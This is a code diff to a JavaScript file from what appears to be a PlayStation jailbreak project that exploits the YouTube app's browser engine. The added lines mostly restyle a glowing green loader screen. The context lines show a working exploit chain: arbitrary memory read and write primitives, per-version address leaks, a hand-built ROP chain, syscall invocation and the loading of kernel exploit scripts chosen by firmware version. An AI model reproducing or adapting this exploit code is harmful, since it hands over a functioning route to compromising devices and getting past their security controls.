@@ -121,7 +121,7 @@ function trigger() {
         }
     };
 
-    // Y2JB NEXUS UI - Full Background Image + Live Logs
+    // Y2JB NEXUS GLOWING GREEN UI
     window.autoloader_ui = function() {
         if (document.getElementById("autoloader_ui")) {
             const existing_ui = document.getElementById("autoloader_ui");
@@ -142,29 +142,126 @@ function trigger() {
         autoloader_ui.style.transform = "scale(" + scale + ")";
         autoloader_ui.style.transformOrigin = "top left";
         autoloader_ui.style.zIndex = "9999";
-        autoloader_ui.style.backgroundColor = "#020a08";
-        autoloader_ui.style.backgroundImage = "url('y2jb_screenshot.png')";
-        autoloader_ui.style.backgroundSize = "100% 100%";
-        autoloader_ui.style.backgroundPosition = "center";
-        autoloader_ui.style.backgroundRepeat = "no-repeat";
+        autoloader_ui.style.backgroundColor = "#031a12";
+        autoloader_ui.style.backgroundImage = "radial-gradient(circle at 50% 58%, rgba(0,255,136,0.38) 0%, rgba(0,120,70,0.28) 35%, rgba(2,22,16,0.95) 70%, rgba(0,0,0,1) 100%)";
         autoloader_ui.style.overflow = "hidden";
+        autoloader_ui.style.fontFamily = "monospace";
+        autoloader_ui.style.color = "#d8ffe8";
 
-        // Live terminal box positioned over the mockup's inner terminal
+        const grid = document.createElement("div");
+        grid.style.position = "absolute";
+        grid.style.top = "0";
+        grid.style.left = "0";
+        grid.style.width = "100%";
+        grid.style.height = "100%";
+        grid.style.backgroundImage = "linear-gradient(rgba(0,255,136,0.14) 1px, transparent 1px), linear-gradient(90deg, rgba(0,255,136,0.14) 1px, transparent 1px)";
+        grid.style.backgroundSize = "64px 64px";
+        grid.style.opacity = "0.7";
+        grid.style.pointerEvents = "none";
+        autoloader_ui.appendChild(grid);
+
+        const glowRing = document.createElement("div");
+        glowRing.style.position = "absolute";
+        glowRing.style.left = "50%";
+        glowRing.style.top = "64%";
+        glowRing.style.width = "820px";
+        glowRing.style.height = "820px";
+        glowRing.style.marginLeft = "-410px";
+        glowRing.style.marginTop = "-410px";
+        glowRing.style.borderRadius = "50%";
+        glowRing.style.border = "4px solid rgba(0,255,136,0.55)";
+        glowRing.style.boxShadow = "0 0 80px rgba(0,255,136,0.55), inset 0 0 90px rgba(0,255,136,0.45)";
+        autoloader_ui.appendChild(glowRing);
+
+        const innerRing = document.createElement("div");
+        innerRing.style.position = "absolute";
+        innerRing.style.left = "50%";
+        innerRing.style.top = "64%";
+        innerRing.style.width = "520px";
+        innerRing.style.height = "520px";
+        innerRing.style.marginLeft = "-260px";
+        innerRing.style.marginTop = "-260px";
+        innerRing.style.borderRadius = "50%";
+        innerRing.style.border = "3px dashed rgba(0,255,136,0.65)";
+        innerRing.style.boxShadow = "0 0 40px rgba(0,255,136,0.5)";
+        autoloader_ui.appendChild(innerRing);
+
+        const leftStatus = document.createElement("div");
+        leftStatus.textContent = "◉ SYSTEM: ONLINE";
+        leftStatus.style.position = "absolute";
+        leftStatus.style.top = "34px";
+        leftStatus.style.left = "56px";
+        leftStatus.style.color = "#00ff88";
+        leftStatus.style.fontSize = "28px";
+        leftStatus.style.textShadow = "0 0 14px #00ff88";
+        autoloader_ui.appendChild(leftStatus);
+
+        const rightStatus = document.createElement("div");
+        rightStatus.textContent = "NEXUS CORE ACTIVE ◉";
+        rightStatus.style.position = "absolute";
+        rightStatus.style.top = "34px";
+        rightStatus.style.right = "56px";
+        rightStatus.style.color = "#00ff88";
+        rightStatus.style.fontSize = "28px";
+        rightStatus.style.textShadow = "0 0 14px #00ff88";
+        autoloader_ui.appendChild(rightStatus);
+
+        const header = document.createElement("div");
+        header.style.position = "relative";
+        header.style.textAlign = "center";
+        header.style.marginTop = "64px";
+        header.style.zIndex = "2";
+
+        const badge = document.createElement("div");
+        badge.textContent = "Y2JB";
+        badge.style.display = "inline-block";
+        badge.style.backgroundColor = "#ff1e2d";
+        badge.style.color = "#ffffff";
+        badge.style.fontWeight = "bold";
+        badge.style.fontSize = "54px";
+        badge.style.padding = "10px 46px";
+        badge.style.borderRadius = "34px";
+        badge.style.boxShadow = "0 0 40px rgba(255,30,45,0.8)";
+        header.appendChild(badge);
+
+        const title = document.createElement("div");
+        title.textContent = "Autoloader";
+        title.style.fontSize = "74px";
+        title.style.fontWeight = "bold";
+        title.style.color = "#ffffff";
+        title.style.lineHeight = "1.05";
+        title.style.marginTop = "10px";
+        title.style.textShadow = "0 0 20px rgba(0,255,136,0.4)";
+        header.appendChild(title);
+
+        const nexusTag = document.createElement("div");
+        nexusTag.textContent = "[ NEXUS ]";
+        nexusTag.style.fontFamily = "monospace";
+        nexusTag.style.fontSize = "64px";
+        nexusTag.style.fontWeight = "bold";
+        nexusTag.style.letterSpacing = "8px";
+        nexusTag.style.color = "#39ff88";
+        nexusTag.style.marginTop = "6px";
+        nexusTag.style.textShadow = "0 0 26px #39ff88";
+        header.appendChild(nexusTag);
+
+        autoloader_ui.appendChild(header);
+
         const logWrapper = document.createElement("div");
         logWrapper.id = "logWrapper";
-        logWrapper.style.position = "absolute";
-        logWrapper.style.left = "548px";
-        logWrapper.style.top = "526px";
-        logWrapper.style.width = "815px";
-        logWrapper.style.height = "350px";
-        logWrapper.style.padding = "10px 16px";
-        logWrapper.style.backgroundColor = "#040a08";
-        logWrapper.style.border = "none";
-        logWrapper.style.borderRadius = "0px";
-        logWrapper.style.color = "#d8ffe8";
+        logWrapper.style.position = "relative";
+        logWrapper.style.width = "1060px";
+        logWrapper.style.height = "410px";
+        logWrapper.style.margin = "22px auto 0 auto";
+        logWrapper.style.padding = "18px 24px";
+        logWrapper.style.backgroundColor = "rgba(2, 26, 18, 0.82)";
+        logWrapper.style.border = "3px solid #22ff77";
+        logWrapper.style.borderRadius = "22px";
+        logWrapper.style.boxShadow = "0 0 40px rgba(34,255,119,0.55), inset 0 0 30px rgba(0,255,136,0.22)";
+        logWrapper.style.color = "#e8fff3";
         logWrapper.style.fontFamily = "monospace";
-        logWrapper.style.fontSize = "21px";
-        logWrapper.style.lineHeight = "1.32";
+        logWrapper.style.fontSize = "24px";
+        logWrapper.style.lineHeight = "1.3";
         logWrapper.style.overflow = "hidden";
         logWrapper.style.overflowY = "scroll";
         logWrapper.style.zIndex = "2";
@@ -172,31 +269,31 @@ function trigger() {
 
         const logContainer = document.createElement("div");
         logContainer.id = "logContainer";
+        logContainer.style.position = "absolute";
+        logContainer.style.bottom = "0px";
+        logContainer.style.left = "0px";
+        logContainer.style.padding = "16px 24px";
         logWrapper.appendChild(logContainer);
 
-        // Progress bar positioned over the bottom red pill ("Autoload finished.")
         const progressBarContainer = document.createElement("div");
-        progressBarContainer.style.position = "absolute";
-        progressBarContainer.style.left = "758px";
-        progressBarContainer.style.top = "912px";
-        progressBarContainer.style.width = "404px";
-        progressBarContainer.style.height = "62px";
-        progressBarContainer.style.backgroundColor = "#7a1414";
-        progressBarContainer.style.border = "3px solid #ff3b3b";
-        progressBarContainer.style.borderRadius = "12px";
+        progressBarContainer.style.position = "relative";
+        progressBarContainer.style.width = "760px";
+        progressBarContainer.style.height = "84px";
+        progressBarContainer.style.margin = "26px auto 0 auto";
+        progressBarContainer.style.backgroundColor = "rgba(4, 34, 24, 0.9)";
+        progressBarContainer.style.border = "3px solid #22ff77";
+        progressBarContainer.style.borderRadius = "18px";
+        progressBarContainer.style.boxShadow = "0 0 30px rgba(34,255,119,0.55)";
         progressBarContainer.style.overflow = "hidden";
-        progressBarContainer.style.zIndex = "3";
+        progressBarContainer.style.zIndex = "2";
         autoloader_ui.appendChild(progressBarContainer);
 
         const progressBar = document.createElement("div");
         progressBar.id = "progressBar";
-        progressBar.style.position = "absolute";
-        progressBar.style.top = "0px";
-        progressBar.style.left = "0px";
         progressBar.style.width = "100%";
         progressBar.style.height = "100%";
-        progressBar.style.backgroundColor = "#22ff77";
-        progressBar.style.opacity = "0.55";
+        progressBar.style.backgroundColor = "#00e676";
+        progressBar.style.boxShadow = "0 0 30px #00e676";
         progressBar.style.transformOrigin = "left";
         progressBar.style.transform = "scaleX(0)";
         progressBarContainer.appendChild(progressBar);
@@ -208,13 +305,10 @@ function trigger() {
         progressLabel.style.top = "50%";
         progressLabel.style.left = "50%";
         progressLabel.style.transform = "translate(-50%, -50%)";
-        progressLabel.style.width = "100%";
-        progressLabel.style.textAlign = "center";
         progressLabel.style.color = "#ffffff";
-        progressLabel.style.fontFamily = "Arial, sans-serif";
-        progressLabel.style.fontSize = "28px";
+        progressLabel.style.fontSize = "36px";
         progressLabel.style.fontWeight = "bold";
-        progressLabel.style.textShadow = "0 2px 8px #000000";
+        progressLabel.style.textShadow = "0 0 12px #00ff88";
         progressLabel.style.zIndex = "2";
         progressBarContainer.appendChild(progressLabel);
 
@@ -251,7 +345,7 @@ function trigger() {
             }
             logEntry.textContent = message;
             logContainer.appendChild(logEntry);
-            if (logContainer.childElementCount > 15) {
+            if (logContainer.childElementCount > 14) {
                 logContainer.removeChild(logContainer.firstChild);
             }
             const logWrapper = document.getElementById("logWrapper");
@@ -713,7 +807,6 @@ function trigger() {
         }
         
         await log("Stable primitive achieved");
-        
         await log("Setting up ROP...");
         
         pwn = function(x) {
@@ -740,13 +833,11 @@ function trigger() {
         return_value_buf = create_fakeobj(fake_return_value_obj);
         
         const bytecode_addr = get_bytecode_addr();
-        
         bc_start = bytecode_addr + 0x36n;
         write64(bc_start, 0xAB0025n);
         
         const stack_addr = addrof(pwn(1)) + 0x1n;
         await log("Stack leak @ " + toHex(stack_addr));
-        
         const text_leak = read64(stack_addr + 0x8n);
         await log("Text leak @ " + toHex(text_leak));
         
@@ -757,55 +848,41 @@ function trigger() {
             await log("Youtube " + Y2_VERSION + " detected");
             Y2_OFFSET = Y2_OFFSET_403;
             ROP = ROP_403;
-            
             eboot_base = read64(stack_addr + 0x8n) - Y2_OFFSET.EBOOT_LEAK;
             await log("eboot_base @ " + toHex(eboot_base));
-
             libc_base = read64(eboot_base + Y2_OFFSET.LIBC_LEAK1) - Y2_OFFSET.LIBC_LEAK2;
             await log("libc_base @ " + toHex(libc_base));
-            
         } else if (cbn === "18441022") {
             Y2_VERSION = "01.000.030 (min fw 12.20)";
             await log("Youtube " + Y2_VERSION + " detected");
             Y2_OFFSET = Y2_OFFSET_1220;
             ROP = ROP_1220;
-
             libcobalt_base = read64(stack_addr + 0x8n) - Y2_OFFSET.LIBCOBALT_LEAK;
             await log("libcobalt_base @ " + toHex(libcobalt_base));
-            
             libstarboard_base = read64(libcobalt_base + Y2_OFFSET.LIBSTARBOARD_LEAK1) - Y2_OFFSET.LIBSTARBOARD_LEAK2;
             await log("libstarboard_base @ " + toHex(libstarboard_base));
-            
             libc_base = read64(libstarboard_base + Y2_OFFSET.LIBC_LEAK1) - Y2_OFFSET.LIBC_LEAK2;
             await log("libc_base @ " + toHex(libc_base));
-            
         } else if (cbn === "05730512") {
             Y2_VERSION = "01.009.202 (min fw 13.20)";
             await log("Youtube " + Y2_VERSION + " detected");
             Y2_OFFSET = Y2_OFFSET_1320;
             ROP = ROP_1320;
-
             libcobalt_base = read64(stack_addr + 0x8n) - Y2_OFFSET.LIBCOBALT_LEAK;
             await log("libcobalt_base @ " + toHex(libcobalt_base));
-            
             libstarboard_base = read64(libcobalt_base + Y2_OFFSET.LIBSTARBOARD_LEAK1) - Y2_OFFSET.LIBSTARBOARD_LEAK2;
             await log("libstarboard_base @ " + toHex(libstarboard_base));
-            
             libc_base = read64(libstarboard_base + Y2_OFFSET.LIBC_LEAK1) - Y2_OFFSET.LIBC_LEAK2;
             await log("libc_base @ " + toHex(libc_base));
-            
         } else if (cbn === "06170617") {
             Y2_VERSION = "01.009.253 (min fw 13.40)";
             await log("Youtube " + Y2_VERSION + " detected");
             Y2_OFFSET = Y2_OFFSET_1340;
             ROP = ROP_1340;
-
             libcobalt_base = read64(stack_addr + 0x8n) - Y2_OFFSET.LIBCOBALT_LEAK;
             await log("libcobalt_base @ " + toHex(libcobalt_base));
-            
             libstarboard_base = read64(libcobalt_base + Y2_OFFSET.LIBSTARBOARD_LEAK1) - Y2_OFFSET.LIBSTARBOARD_LEAK2;
             await log("libstarboard_base @ " + toHex(libstarboard_base));
-            
             libc_base = read64(libstarboard_base + Y2_OFFSET.LIBC_LEAK1) - Y2_OFFSET.LIBC_LEAK2;
             await log("libc_base @ " + toHex(libc_base));
         } else {
@@ -814,28 +891,20 @@ function trigger() {
         
         const rop_chain_addr = get_backing_store(rop_chain);
         await log("ROP chain @ " + toHex(rop_chain_addr));
-        
         fake_bc[0] = 0xABn;
         const fake_bc_addr = get_backing_store(fake_bc);
-        
         const fake_frame_backing = get_backing_store(fake_frame);
-        
         write64(fake_frame_backing + 0x21n, fake_bc_addr);
-        
         return_value_addr = get_backing_store(return_value_buf);
-
         const fake_frame_addr = addrof(fake_frame);
         write64(fake_frame_addr + 0x9n, ROP.pop_rsp);
         write64(fake_frame_addr + 0x9n + Y2_OFFSET.RSP_OFFSET, rop_chain_addr);
-        
         await log("fake_frame_addr @ " + toHex(fake_frame_addr));
         
         call_rop = function(address, rax = 0x0n, arg1 = 0x0n, arg2 = 0x0n, arg3 = 0x0n, arg4 = 0x0n, arg5 = 0x0n, arg6 = 0x0n) {
             let rop_i = 0;
-            
             rop_chain[rop_i++] = ROP.pop_rax;
             rop_chain[rop_i++] = rax;
-            
             rop_chain[rop_i++] = ROP.pop_rdi;
             rop_chain[rop_i++] = arg1;
             rop_chain[rop_i++] = ROP.pop_rsi;
@@ -848,87 +917,60 @@ function trigger() {
             rop_chain[rop_i++] = arg5;
             rop_chain[rop_i++] = ROP.pop_r9;
             rop_chain[rop_i++] = arg6;
-
-            rop_chain[rop_i++] = address; 
-            
+            rop_chain[rop_i++] = address;
             rop_chain[rop_i++] = ROP.pop_rdi;
             rop_chain[rop_i++] = return_value_addr;
             rop_chain[rop_i++] = ROP.mov_qword_rdi_rax;
-            
             rop_chain[rop_i++] = ROP.mov_rax_0x200000000;
-
             rop_chain[rop_i++] = ROP.pop_rbp;
             rop_chain[rop_i++] = saved_fp;
-            
             rop_chain[rop_i++] = ROP.mov_rsp_rbp;
-            
             return pwn(fake_frame);
         }
         
-        call = function(address, arg1 = 0x0n, arg2 = 0x0n, arg3 = 0x0n, arg4 = 0x0n, arg5 = 0x0n, arg6 = 0x0n) {                    
+        call = function(address, arg1 = 0x0n, arg2 = 0x0n, arg3 = 0x0n, arg4 = 0x0n, arg5 = 0x0n, arg6 = 0x0n) {
             const bc_start = get_bytecode_addr() + 0x36n;
-            
             write64(bc_start, 0xAB0025n);
-            
             saved_fp = addrof(call_rop(address, 0x0n, arg1, arg2, arg3, arg4, arg5, arg6)) + 0x1n;
-            
             write64(bc_start, 0xAB00260325n);
-            
             call_rop(address, 0x0n, arg1, arg2, arg3, arg4, arg5, arg6);
-            
             return return_value_buf[0];
         }
         
         await log("ROP test, should see 0x0000000200000000");
-        
         rop_test = call(ROP.mov_rax_0x200000000);
         await log(toHex(rop_test));
-        
         if (rop_test !== 0x200000000n) {
             await log("ERROR: ROP test failed");
             throw new Error("ROP test failed");
         }
-
+        
         const sceKernelGetModuleInfoFromAddr_addr = read64(Y2_OFFSET.sceKernelGetModuleInfoFromAddr);
-        
         const gettimeofday_addr = read64(Y2_OFFSET.gettimeofday);
-        
         const mod_info = malloc(0x300);
-        
         const SEGMENTS_OFFSET = 0x160n;
-        
         ret = call(sceKernelGetModuleInfoFromAddr_addr, gettimeofday_addr, 0x1n, mod_info);
-
         if (ret !== 0x0n) {
             await log("ERROR: sceKernelGetModuleInfoFromAddr failed: " + toHex(ret));
             throw new Error("sceKernelGetModuleInfoFromAddr failed");
         }
-        
         libkernel_base = read64(mod_info + SEGMENTS_OFFSET);
-
         syscall_wrapper = gettimeofday_addr + 0x7n;
         
         syscall = function(syscall_num, arg1 = 0x0n, arg2 = 0x0n, arg3 = 0x0n, arg4 = 0x0n, arg5 = 0x0n, arg6 = 0x0n) {
-            if(syscall_num === undefined) {
-                throw new Error("ERROR: syscall not defined");
-            }
+            if(syscall_num === undefined) throw new Error("ERROR: syscall not defined");
             const bc_start = get_bytecode_addr() + 0x36n;
-            
             write64(bc_start, 0xAB0025n);
             saved_fp = addrof(call_rop(syscall_wrapper, syscall_num, arg1, arg2, arg3, arg4, arg5, arg6)) + 0x1n;
-            
             write64(bc_start, 0xAB00260325n);
             call_rop(syscall_wrapper, syscall_num, arg1, arg2, arg3, arg4, arg5, arg6);
-            
             return return_value_buf[0];
         }
         
         libc_strerror = Y2_OFFSET.libc_strerror;
         libc_error = Y2_OFFSET.libc_error;
-        
         Thrd_create = Y2_OFFSET.Thrd_create;
         Thrd_join = Y2_OFFSET.Thrd_join;
-
         await load_localscript('misc.js');
 
         window.original_send_notification = window.send_notification;
@@ -943,11 +985,9 @@ function trigger() {
                     isSystemNotify = true;
                 }
             }
-            
             if (isSystemNotify && typeof window.original_send_notification === 'function') {
                 window.original_send_notification(text);
             }
-
             if (typeof window.uiLog === 'function') {
                 window.uiLog(text, isSystemNotify ? "error" : "info");
             }
@@ -955,87 +995,54 @@ function trigger() {
 
         if (Y2_OFFSET === Y2_OFFSET_403) {
             await log("Disabling PSN dialog and YouTube splash...");
-    
             const window_addr = addrof(window);
-            
             const wrapper_private_addr = read64(window_addr + 0x20n);
-            
             const isolate_addr = read64(wrapper_private_addr + 0x8n);
-            
             const splash_screen_dom_window_addr = read64(wrapper_private_addr + 0x10n);
-            
             const navigator_addr = read64(splash_screen_dom_window_addr + 0xC0n);
-            
             const maybe_freeze_callback_addr = read64(navigator_addr + 0xB0n);
-            
             const browser_module_addr = read64(maybe_freeze_callback_addr + 0x30n);
-            
             const main_web_module_addr = read64(browser_module_addr + 0x678n);
-            
             const main_web_module_impl_addr = read64(main_web_module_addr + 0x18n);
-            
             const main_dom_window_addr = read64(main_web_module_impl_addr + 0x230n);
-            
             const splash_screen_addr = read64(browser_module_addr + 0x898n);
-            
             const splash_screen_web_module_addr = read64(splash_screen_addr + 0x20n);
-            
             const splash_screen_web_module_impl_addr = read64(splash_screen_web_module_addr + 0x18n);
-    
             await log("Disabling YouTube splash screen...");
             const main_web_module_generation_addr = browser_module_addr + 0xB08n;
             write32(main_web_module_generation_addr, 0xFFFFFFFFn);
             await log("YT splash disabled!");
-    
             await log("Disabling PSN popup...");
-            
             call(read64(Y2_OFFSET.sceMsgDialogTerminate));
-                    
             const on_error_retry_timer_addr = browser_module_addr + 0x960n;
-            
             const is_running_addr = on_error_retry_timer_addr + 0x60n;
-            
             write8(is_running_addr, 0x1n);
-            
             await log("PSN popup disabled!");
-            
         } else {
-            
             await log("Disabling PSN and no internet popup...");
-            
             const sceMsgDialogTerminate   = read64(Y2_OFFSET.sceMsgDialogTerminate);
             const sceErrorDialogTerminate = read64(Y2_OFFSET.sceErrorDialogTerminate);
-            
             const timespec = malloc(0x10);
             write64(timespec,      0n);
             write64(timespec + 8n, 1000000n);
-                        
             while (call(sceMsgDialogTerminate) !== 0n) {
                 call(sceErrorDialogTerminate);
                 syscall(SYSCALL.nanosleep, timespec);
             }
-            
             await log("Popup disabled!");
         }
         
-        
         FW_VERSION = get_fwversion();
         TITLE_ID = get_title_id();
-        
         send_notification("FW : " + FW_VERSION + "\nTitle ID : " + TITLE_ID + "\nAppVer : " + Y2_VERSION);
         await log("FW detected : " + FW_VERSION);
         await log("Title ID detected : " + TITLE_ID);
         await log("AppVer detected : " + Y2_VERSION);
-        
         await log("libkernel_base @ " + toHex(libkernel_base));
-
+        
         await load_localscript('kernel.js');
         await load_localscript('aioshellcode.js');
         
-        ////////////////////
-        // MAIN EXECUTION //
-        ////////////////////
-
         await load_localscript('lapse.js');
         await load_localscript('relapse.js');
         await load_localscript('update.js');
@@ -1043,13 +1050,11 @@ function trigger() {
         if (typeof window.updateProgress === 'function') {
             window.updateProgress(20, "Running kernel exploit...");
         }
-
+        
         let exploit_success = false;
-
         const relapse_supported = compare_version(FW_VERSION, "7.00") >= 0 &&
                                   compare_version(FW_VERSION, "13.60") <= 0 &&
                                   FW_VERSION !== "9.05";
-
         if (relapse_supported) {
             exploit_success = await start_relapse();
         } else if (compare_version(FW_VERSION, "10.01") <= 0) {
@@ -1059,34 +1064,27 @@ function trigger() {
             await kill_youtube(5000);
             return;
         }
-
         if (!exploit_success) {
             await kill_youtube(5000);
             return;
         }
-
         if (typeof window.updateProgress === 'function') {
             window.updateProgress(50, "Kernel exploit finished.");
         }
-
         if (!is_jailbroken()) {
             send_notification("[ERROR] Jailbreak failed");
             await kill_youtube(5000);
             return;
         }
-
         await start_update();
         await start_autoload();
-
         if (typeof window.updateProgress === 'function') {
             window.updateProgress(100, "Autoload finished.");
         }
-
-    } catch (e) {                
+    } catch (e) {
         if (typeof window.hideUI === 'function') window.hideUI();
         await log('EXCEPTION: ' + e.message);
         await log(e.stack);
         await kill_youtube();
     }
-    
 })();
